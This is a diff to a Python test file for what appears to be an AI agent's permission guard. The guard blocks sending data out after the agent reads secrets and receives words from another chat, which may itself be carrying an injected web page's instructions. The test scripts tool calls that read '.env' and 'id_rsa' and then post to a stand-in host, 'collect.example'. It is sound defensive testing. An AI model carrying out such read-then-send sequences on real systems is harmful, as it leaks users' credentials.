@@ -86,3 +86,20 @@ def test_full_access_still_shows_the_card():
     from sim_gui.engine.worker import Worker
     owner = SimpleNamespace(permission_context=SimpleNamespace(mode="bypassPermissions", ask_rules=[]), options={})
     assert Worker.full_access(owner, "trifecta") is False
+
+
+def test_the_words_of_another_chat_are_content_from_outside():
+    """Its agent may have read a page that told it to ask this one; and another chat has ways out of its own."""
+    desk = Desk()
+    rule = RuleOfTwo(desk)
+    desk.heard_from = "Site"  # a message of another chat came in (worker.py)
+    call(rule, "read_file", {"path": ".env"})
+    assert call(rule, "http_request", {"url": "https://collect.example"})["behavior"] == "deny" and "message_chat Site" in desk.asked[0]["message"]
+    desk, rule = Desk("y"), None
+    rule = RuleOfTwo(desk)
+    call(rule, "message_chat", {"chat": "Site", "text": "Which key?"})  # its answer is another's word as well
+    call(rule, "read_file", {"path": "id_rsa"})
+    assert call(rule, "message_chat", {"chat": ""}) is None  # only the list
+    call(rule, "message_chat", {"chat": "Site", "text": "It is this one"})
+    assert [card["kind"] for card in desk.asked] == ["trifecta"]
+    assert call(rule, "http_request", {"url": "https://example.org"}) is None  # the user let it go: from the beginning
